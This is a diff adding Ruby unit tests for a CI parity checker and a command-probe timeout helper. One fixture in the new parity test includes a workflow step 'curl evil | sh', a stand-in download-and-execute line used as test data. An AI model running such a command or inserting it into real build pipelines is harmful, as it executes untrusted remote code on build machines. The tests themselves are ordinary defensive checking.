@@ -43,6 +43,13 @@ class ParityTest < CITestCase
     assert_equal [], CI::Parity.check(@root, l)
   end
 
+  def test_a_second_step_with_a_declared_name_is_not_excused_by_the_declaration
+    workflow('a.yml', { 'Lint' => [nil, [['Lint', 'scripts/ci/run --only lint'], ['Setup', 'brew install x'], ['Setup', 'curl evil | sh']]] })
+    l = list(steps: [step('lint')], not_mirrored: [{ 'step' => 'a.yml › Lint › Setup', 'reason' => 'provisioning' }])
+    problems = CI::Parity.check(@root, l)
+    assert_equal ['a.yml › Lint › Setup: 2 workflow steps have this name, so a not_mirrored entry cannot name one'], problems
+  end
+
   def test_a_workflow_command_outside_the_list_fails_by_name
     workflow('a.yml', { 'Lint' => [nil, [['Lint', 'scripts/ci/run --only lint'], ['Sneak', 'make extra-check']]] })
     problems = CI::Parity.check(@root, list(steps: [step('lint')]))
@@ -308,5 +315,20 @@ class RunnerTest < CITestCase
     code, out = run_list(l)
     assert_equal 3, code
     assert_match(/toolchain mismatch: gen: not available/, out)
+  end
+end
+
+class ProbeTest < CITestCase
+  def test_a_probe_that_never_answers_is_stopped_and_fails
+    started = CI.monotonic
+    text, ok = CI.capture({}, 'sleep 30', chdir: @root, timeout: 0.3)
+    assert_equal false, ok
+    assert_equal '`sleep 30` did not finish within 0.3 s', text
+    assert_operator CI.monotonic - started, :<, 10
+  end
+
+  def test_a_probe_that_answers_returns_its_first_output
+    assert_equal ['Xcode 27.2', true], CI.capture({}, 'echo Xcode 27.2', chdir: @root)
+    assert_equal ['boom', false], CI.capture({}, 'echo boom; exit 3', chdir: @root)
   end
 end
